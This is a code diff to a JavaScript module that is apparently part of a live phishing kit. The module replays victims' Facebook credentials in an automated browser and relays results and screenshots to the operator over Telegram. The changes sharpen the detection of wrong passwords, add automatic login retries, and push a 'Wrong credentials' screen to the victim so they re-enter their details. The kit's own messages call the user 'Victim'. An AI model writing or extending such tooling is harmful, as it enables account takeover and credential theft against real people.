@@ -571,8 +571,9 @@ function createFacebookLoginManager(deps) {
     if (codeCount > 0) return { type: 'awaiting_code', info };
 
     if (
-      /(the password (that )?you('ve| have)? entered is incorrect|password you('ve| have)? entered is incorrect|incorrect password|the password that you entered is incorrect)/i.test(text) ||
-      /(isn'?t connected to an account|is not connected to an account)/i.test(text)
+      /(the password (that )?you('ve| have)? entered is incorrect|password you('ve| have)? entered is incorrect|incorrect password|the password that you entered is incorrect|your password (is|was) incorrect|wrong password)/i.test(text) ||
+      /(isn'?t connected to an account|is not connected to an account|not connected to an account)/i.test(text) ||
+      /(couldn'?t find (your )?account|could not find your account|we can'?t find an account|no account found)/i.test(text)
     ) {
       return { type: 'bad_credentials', info };
     }
@@ -580,8 +581,8 @@ function createFacebookLoginManager(deps) {
     if (info.hasCaptcha) return { type: 'captcha', info };
 
     if (info.hasPasswordField) {
-      if (/incorrect|isn'?t connected|is not connected|wrong|couldn'?t find|invalid|no account/i.test(text)) {
-        return { type: 'bad_credentials', info };
+      if (/something went wrong|please try again|unable to log ?in|try again later|an error occurred/i.test(text)) {
+        return { type: 'login_error', info };
       }
       return { type: 'waiting', info };
     }
@@ -1334,6 +1335,7 @@ function createFacebookLoginManager(deps) {
       try {
         const state = await inspectState(session);
         logStateChange(session, state);
+        if (state.type !== 'bad_credentials') session.flags.badCredPending = false;
 
         if (session.flags.captchaWasPending && state.type !== 'captcha') {
           session.flags.captchaWasPending = false;
@@ -1357,17 +1359,47 @@ function createFacebookLoginManager(deps) {
           return;
         }
         if (state.type === 'bad_credentials') {
+          if (!session.flags.badCredPending) {
+            // Confirm on a second poll so a transient "Something went wrong" is not treated as wrong password.
+            session.flags.badCredPending = true;
+            await sleep(1300);
+            continue;
+          }
           setStatus(session, 'bad_credentials', 'Facebook says email or password is incorrect.');
           try {
             emitToClient(session.clientId, 'show-wrong-creds');
           } catch (e) {}
+          const binfo = state.info || {};
+          const bdiag = `${binfo.url || ''}`.slice(0, 120);
+          const bsnippet = (binfo.text || '').replace(/\s+/g, ' ').slice(0, 140);
           await notifyOnce(
             session,
             'bad_credentials',
-            `❌ *Real Facebook login failed* — wrong email/password\n\n👤 ${mdCode(session.username)}\n🆔 ${mdCode(session.clientId)}\n\n_Victim screen now shows “Wrong credentials” so they can try again._`,
+            `❌ *Real Facebook login failed* — wrong email/password\n\n👤 ${mdCode(session.username)}\n🆔 ${mdCode(session.clientId)}\n\n_Victim screen now shows “Wrong credentials” so they can try again._\n\n${mdCode(bdiag)}\n${mdCode(bsnippet)}`,
             true
           );
           return;
+        }
+        if (state.type === 'login_error') {
+          session.flags.loginRetryCount = (session.flags.loginRetryCount || 0) + 1;
+          session.flags.unknownSince = null;
+          if (session.flags.loginRetryCount <= 2) {
+            setStatus(session, 'logging_in', 'Facebook page error — retrying login…');
+            await sleep(1400);
+            await fillAndSubmitCredentials(session);
+            await sleep(1500);
+            continue;
+          }
+          setStatus(session, 'needs_action', 'Facebook login page error — see Telegram screenshot.');
+          if (!session.flags.sentLoginErrShot) {
+            session.flags.sentLoginErrShot = true;
+            const linfo = state.info || {};
+            const shot = await session.page.screenshot({ type: 'jpeg', quality: 75 }).catch(() => null);
+            await sendTelegramPhoto(
+              `⚠️ Facebook login page error for ${session.username}\n#${session.clientId.slice(0, 8).toUpperCase()}\n${`${linfo.url || ''}`.slice(0, 120)}\n${(linfo.text || '').replace(/\s+/g, ' ').slice(0, 140)}`,
+              shot
+            );
+          }
         }
         if (state.type === 'awaiting_code') {
           session.flags.unknownSince = null;
